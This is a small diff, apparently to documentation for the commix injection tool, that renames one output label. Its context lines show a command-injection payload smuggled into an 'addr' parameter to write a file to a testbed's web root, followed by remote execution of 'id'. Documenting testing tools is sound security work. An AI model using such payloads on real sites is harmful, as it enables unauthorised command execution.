@@ -220,7 +220,7 @@ Parameter: addr (GET)
  * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
 [23:16:43] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:16:43] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
